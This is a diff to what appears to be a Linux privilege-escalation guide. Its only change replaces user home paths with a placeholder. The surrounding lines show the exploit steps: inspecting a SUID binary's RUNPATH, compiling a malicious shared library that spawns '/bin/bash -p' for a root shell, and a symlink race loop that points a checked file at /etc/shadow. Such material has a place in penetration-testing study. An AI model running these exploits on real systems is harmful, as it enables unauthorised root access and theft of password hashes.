@@ -246,7 +246,7 @@ export PATH=/tmp:$PATH
 ```bash
 # Check RPATH/RUNPATH
 readelf -d /usr/local/bin/suid_binary | grep -i path
-# RUNPATH: /home/user/lib
+# RUNPATH: <WORKDIR>/lib
 
 # Check what libraries it needs
 ldd /usr/local/bin/suid_binary
@@ -262,7 +262,7 @@ void pwn() {
     system("/bin/bash -p");
 }
 EOF
-gcc -shared -fPIC -o /home/user/lib/libcustom.so /tmp/evil.c
+gcc -shared -fPIC -o <WORKDIR>/lib/libcustom.so /tmp/evil.c
 
 # Run the SUID binary → root shell
 ```
@@ -275,7 +275,7 @@ gcc -shared -fPIC -o /home/user/lib/libcustom.so /tmp/evil.c
 
 # Race: swap file between check and open
 while true; do
-    ln -sf /home/user/allowed.txt /tmp/userfile
+    ln -sf <WORKDIR>/allowed.txt /tmp/userfile
     ln -sf /etc/shadow /tmp/userfile
 done &
 
